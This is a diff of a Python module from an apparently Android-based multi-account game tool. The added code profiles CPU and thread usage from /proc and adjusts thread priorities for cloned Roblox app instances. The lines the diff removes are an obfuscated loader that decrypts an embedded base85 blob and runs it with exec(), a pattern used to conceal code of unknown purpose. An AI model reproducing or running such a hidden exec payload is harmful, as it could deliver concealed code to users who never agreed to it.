@@ -1,12 +1,134 @@
-# bss-android public build
-import base64 as _b, hashlib as _h, zlib as _z
-def _l(_p, _k):
-    _d, _key = _b.b85decode(_p), _b.b85decode(_k)
-    _o, _s, _i = bytearray(len(_d)), _h.sha256(_key).digest(), 0
-    while _i < len(_d):
-        for _j, _v in enumerate(_d[_i:_i + 32]):
-            _o[_i + _j] = _v ^ _s[_j]
-        _s = _h.sha256(_s + _key).digest()
-        _i += 32
-    return _z.decompress(_o).decode('utf-8')
-exec(compile(_l('W=o&uE5fh5JniF3$xx29WFYr0#;!L0<YX%gK|%^F#qL%ReU^XN{K}#G)RekK4+is7sv0^60Hqyw$2c_sAplPerc&*S-h&%3ksPMUBwD1DFY!m|Z_f*8Dlf#9XIvF#Rpc<dY^o8>kSzN?#}OkoDax4kZN)>DCwkRY+zrZ3*DR^}=f@Jt$>YXy@5ttXZi6%IJVb{6?qC?f!O$gZFiz6BkYBoOLiLV?wgL7nPBZV^uvGOTcVEcrRELfk7Xu@?M7wIq02AsPMl?XD=fX*1tDT|i@-A3;*iYVeIwUzhZoJ7qx3#H*e+#{{>zh0UtR%(Uca@>cFaXhxN=<<8!iho$C92vi@TpBidj|N`!`-@;+<Mhg+Dx1z75It{2#wlpR3|)D8vI2uh;+{)d}=lMnn&1ZdMO_ZxsGxl@uPAD7CeT^l*D+zx?cuuTvd`*X6U=tHPaSf_uVd@byXi0`lx>Rj5;+1?T`B=*Fp9Mp!CiRICcr<X5cs4PK0IV=;!lPY_269<{1>@7|qTbu5<$u@W&eBTTah)N+ZMaGC!Dx?J%50k3(<pl3XO5Jcj*+FWFL6+zfd4Ee#9)k>lAD%_J|v{7}^*o%KSE$CU+?OVobyOpAN|6v_WDEX{;76yab;(BX07nx2c_tN-qg;cJl=-EZGW)gtkPB4JJ5BnFheB(R_}f%%+)qgMp5t9xY#tiEDGMjaTB9(BKz%Ibk)t97onXF~s3H-B^=*19fbt(9AYOmNvvUV^QBP^VI0u?rJh%E920&`xkLi++_{vX3Z@A#iltT4m%}y_EEA7Kok+>WB4Dy)uv}q80xh;_?4AMhnkWW{re!xsl$NhQFZ5fA0e6%JX>XmWI#5Na~^N(Il^E18br+26-^OqCyGE{pt9%yo;F1R19)|WrpzOrXW`3JV=uIONzBh5%!e9XeK$JHl_e93?<~bB4H3xHu4?cs(^u%5L*l@w@G<_rl{xKg}kK>76KJbKw2oRT9}0XTdv8B3(Y@Z#k!O<bp%g=c1EGCXtt_;KkjCtgqb48K-@0vH`Fn-2HJ+bRgs_1<JSxZzn?$prrXRp_J;yNy2=I+zFriRO8tf5{B33rO%s6&&)@w?-SJMtHwEfQ^+F-f5&khwjBw1n2GZ+$=r}op`B}RMuhrTDxs<elQ+f6}yY-}+amGM2t&zz)2d~Jr7I|FNG-_@0JdOq9uy=DD&xjkKP-$lZpZ4n+uNBd`#3ACvDOevX!?4Q9l#Ou5sr>!`i@ep!a#PJGcUx%kzZQ5<bBA!WN}-C`KarFTH4q8jKsja5v#gx*yF_(1DTnQT^we-VLP?lO!=F;oG$d1V*<L5dOyFC%q1p#-^?C#gAEkwxa+}Ow2PnDW)^Ba8KeMF^ngz;6s*I+_lln$!fR6_@0SoSzd)!URVdV(%w&aG1fx9QqQSijkokDT0{K?&@*b0V`dQOt``H_DeDes~)Gvf=9Q`~nAl4bQLgRa5a<{9K*AuaEL4{y#LyEwS;CyDq`?u`-3jH&+rVpd8sTllEt@+=FZ-d^!iv6#sq7^D6cPpqeX5M>nC7cL#3RpMPjftDl_KQsQHLPqsVXuOO_t$4vXh1>hf3zovBnj}YEAKyy8?pllgetL2Sxa0S=cm16;Qld%Clmix@!ej&HBxfCMuZSCM@N4evA@dP5R~3~{Y}9gvAJ{BiFd=yS)Yg3EFY91q1pA4^Yxm!AIF3t^0MjFLA2BR=YksnqZ?x!1kslWQB!oS!P(Sl^LsH*sN<=*%IdTHM$n2QZG@X<2qZ=hS_a+n#4!j4^81rJO2hHv0wkjL)w{L#F=<el5g>Gt1-0_@fP#&BPtNNNX{WFPQQINHE%3lr;=y6a~2NTRlf@1VZ;Q-kxObPq7F#er)tRbO+b2u)WJaKLc;&|k|@Wt4cEg0sEOZKdtktz}W4n^sH(^t><VGA0~3u@S>kUkbB#IOEj{jAlho%8(N9zSd>Thva+u}95=nd{E+g$j%t8r_yzEZOd#WZPS`Dh^cuhv`<cDMcemX0LNxZx`Wg($D}1;|}c!+A#k`ujQU%fZhC5H*u}}QCB>I@dnX7cI?4}>nU|rE30;#8r+%X!SHb-wE1rO_9LNx$<0?LysMDrCEay(1Xr<lh|a3sRtC9jg_&DRX1o=0X6VUMX`#$`7$qF$emr;Y&;s1L=u{Yy`-ZnQD*d2p{B#cpXIaZiZgt(S)d)!+<6<e)7CF@>!ek9di=DE04x{X3Ml1MS8njus(OL~*dkvMs+BF%0s8XkL__+b|Zrc=x__=Ij;zyffB#Xeh!q7uV5fVtE!Cy4}3)ecIf8oc6w3fhjEvN!D-uavNcibh{e~16c68os>&`eHlC*MzFsI93+rN1$0?QL409Lb9>UCF{CDQnqi6J8EBsBc?Rb10=a6vdgR3iDDPFm_{5xafozwoMc?Ke;=M0Vzrh_<n4AW=s8Kl(}0@nBp6uuo{~0zOa^QV6%du9Wr8Uu&gXI=#-7JA5fUW12<uT5OgV5ASh-zhfqmI_F7o5b4n>=xLrRRc{~AMnI5;1k3Mht=!k{vX30-M^_B#VZ^oy#(N8<^WjxM^47ZxvyR$yIqvR%n>KT*aPl&4i{d|bxLv!<Q2*$!IVoL0nsP{c=<$DjafN4B(1*ZSKsGBLFf8oHDL#g)I=9v^77>3L|>n9u2HD=tAtbn1SKU#Uzt~siEKhk=jKRgl{o}<8)%J$P*(z>g1D=XbiKzk(XAz5lUND5Rh)?i!Vn(8oq5vGYXHQ^LJg0Nr0R#_URsMrS7Fjs8W;zm^L7R+kNfAW+{UDvOiBoZ$^WKbx8vTl^7Q@DnQFA>l#FXX@&O(2YT7Csrr5>Yp=5DLPFC^zRG*fzEwR)@q*_O_!yW*C?uy{uYwQA1{dagxNug@y%VC{KI4BB)9|Qi_A{-jSEVrDc8pQL&{h`n0SAn@o{rBH4Aod`GOG=8nZ#{<DZ|=%^$fqEwE~l?}8v>50eRDdyc1Q^wHKB##9`mC?-_Q>5J', '-V<JA6->V_0gFw}<sOhCE-AgnBQ*rL'), globals().get('__file__', '<bss_android/load.py>'), 'exec'), globals())
+import json
+import os
+import re
+import signal
+import sys
+import time
+from . import procs
+from .common import account_workspace_dir, load_config
+TICKS = 100
+FIRST = ('RBX_Worker', 'FunctionMarshal')
+LATER = ('FMOD', 'AudioTrack', 'AAudio')
+
+def _stat(path: str) -> tuple[str, int, int] | None:
+    try:
+        text = procs._read(path)
+        name, rest = (text[text.index('(') + 1:text.rindex(')')], text[text.rindex(')') + 2:].split())
+        return (name, int(rest[11]) + int(rest[12]), int(rest[16]))
+    except (OSError, ValueError, IndexError):
+        return None
+
+def _cores() -> dict[str, tuple[int, int]]:
+    out = {}
+    for line in procs._read(f'{procs.PROC}/stat').splitlines():
+        if re.match('cpu\\d* ', line):
+            n = [int(x) for x in line.split()[1:9]]
+            out[line.split()[0]] = (sum(n), sum(n) - n[3] - n[4])
+    return out
+
+def _threads(pid: int) -> dict[str, tuple[str, int, int]]:
+    try:
+        tids = os.listdir(f'{procs.PROC}/{pid}/task')
+    except OSError:
+        return {}
+    return {t: s for t in tids if (s := _stat(f'{procs.PROC}/{pid}/task/{t}/stat'))}
+
+def _swapped() -> tuple[int, int]:
+    try:
+        kb = dict((line.split()[:2] for line in procs._read(f'{procs.PROC}/vmstat').splitlines() if line.startswith('pswp')))
+        return (int(kb.get('pswpin', 0)), int(kb.get('pswpout', 0)))
+    except (OSError, ValueError):
+        return (0, 0)
+
+def _snapshot(clones: dict[str, int]) -> dict:
+    every = {}
+    for pid in os.listdir(procs.PROC):
+        if pid.isdigit() and (s := _stat(f'{procs.PROC}/{pid}/stat')):
+            every[pid] = (procs._name(pid) or f'[{s[0]}]', s[1], s[2])
+    return {'cores': _cores(), 'procs': every, 'threads': {p: _threads(pid) for p, pid in clones.items()}, 'swap': _swapped()}
+
+def report(pkgs: list[str], seconds: float=5) -> dict:
+    clones = procs.find(pkgs)
+    a, t0 = (_snapshot(clones), time.monotonic())
+    time.sleep(seconds)
+    b, took = (_snapshot(clones), time.monotonic() - t0)
+    share = lambda new, old: round((new - old) * 100 / TICKS / took, 1)
+    used = [(share(n[1], a['procs'][p][1]), n[0], n[2]) for p, n in b['procs'].items() if p in a['procs']]
+    busy = {c: round(100 * (n[1] - a['cores'][c][1]) / max(1, n[0] - a['cores'][c][0])) for c, n in b['cores'].items() if c in a['cores']}
+    out = {'seconds': round(took, 1), 'cores_busy_pct': {c: v for c, v in busy.items() if c != 'cpu'}, 'busy': busy.get('cpu', 0) * max(1, len(busy) - 1), 'seen_here': round(sum((u[0] for u in used))), 'programs': [{'name': n, 'pct': u, 'nice': nice} for u, n, nice in sorted(used, reverse=True)[:15]], 'swap_pages_per_s': [round((y - x) / took) for x, y in zip(a['swap'], b['swap'])], 'cpusets': {g or 'all': procs._cpus(g) for g in ('', 'foreground', 'top-app', 'background', 'system-background', 'restricted')}, 'clones': {}}
+    for pkg, pid in clones.items():
+        kinds = {}
+        for tid, (name, ticks, nice) in b['threads'][pkg].items():
+            if tid in a['threads'][pkg]:
+                k = kinds.setdefault(re.sub('[\\d:#._-]+$', '', name) or name, {'threads': 0, 'pct': 0.0, 'nice': set()})
+                k['threads'], k['pct'] = (k['threads'] + 1, k['pct'] + share(ticks, a['threads'][pkg][tid][1]))
+                k['nice'].add(nice)
+        try:
+            group = procs._read(f'{procs.PROC}/{pid}/cpuset').strip()
+        except OSError:
+            group = None
+        out['clones'][pkg] = {'cpuset': group, 'threads': [{'name': n, 'count': k['threads'], 'pct': round(k['pct'], 1), 'nice': sorted(k['nice'])} for n, k in sorted(kinds.items(), key=lambda x: -x[1]['pct'])[:12]]}
+    return out
+
+def frames(cfg: dict) -> dict[str, float]:
+    out = {}
+    for acc in cfg.get('accounts', []):
+        for file, field in (('presence.json', 'fps'), ('agent-state.json', 'framesPerSecond')):
+            try:
+                m = re.search(f'"{field}":([\\d.]+)', procs._read(os.path.join(account_workspace_dir(acc.get('userId')), file)))
+            except OSError:
+                continue
+            if m:
+                out[str(acc.get('name'))] = float(m.group(1))
+                break
+    return out
+
+def renice(pids: list[int], set_nice=None) -> dict[int, int]:
+    set_nice = set_nice or (lambda tid, n: os.setpriority(os.PRIO_PROCESS, tid, n))
+    had = {}
+    for pid in pids:
+        for tid, (name, _ticks, nice) in _threads(pid).items():
+            want = -8 if name.startswith(FIRST) else 10 if name.startswith(LATER) else None
+            if want is not None and want != nice:
+                try:
+                    set_nice(int(tid), want)
+                    had[int(tid)] = nice
+                except OSError:
+                    pass
+    return had
+
+def put_back(had: dict[int, int], set_nice=None):
+    set_nice = set_nice or (lambda tid, n: os.setpriority(os.PRIO_PROCESS, tid, n))
+    for tid, nice in had.items():
+        try:
+            set_nice(tid, nice)
+        except OSError:
+            pass
+
+def trial(slot: int | None, part: int=180):
+    cfg = load_config()
+    pkgs = [a['pkg'] for a in cfg['accounts'] if a.get('enabled') and slot in (None, a.get('slot'))]
+    had = {}
+    try:
+        for on in (False, True, False, True):
+            had = renice(list(procs.find(pkgs).values())) if on else had
+            time.sleep(45)
+            rows = []
+            while len(rows) * 5 < part - 45:
+                rows.append(frames(cfg))
+                time.sleep(5)
+            means = {n: round(sum((r[n] for r in rows if n in r)) / sum((n in r for r in rows)), 1) for n in rows[-1]}
+            print('game first' if on else 'as it was ', means, 'sum', round(sum(means.values()), 1), f'({len(had)} threads changed)' if on else '', flush=True)
+            if on:
+                put_back(had)
+                had = {}
+    finally:
+        put_back(had)
+if __name__ == '__main__':
+    if sys.argv[1:2] == ['try']:
+        for name in ('SIGHUP', 'SIGTERM'):
+            if hasattr(signal, name):
+                signal.signal(getattr(signal, name), lambda *_: sys.exit(1))
+        trial(int(sys.argv[2]) if len(sys.argv) > 2 else None)
+    else:
+        print(json.dumps(report([a['pkg'] for a in load_config().get('accounts', []) if a.get('pkg')]), indent=1))
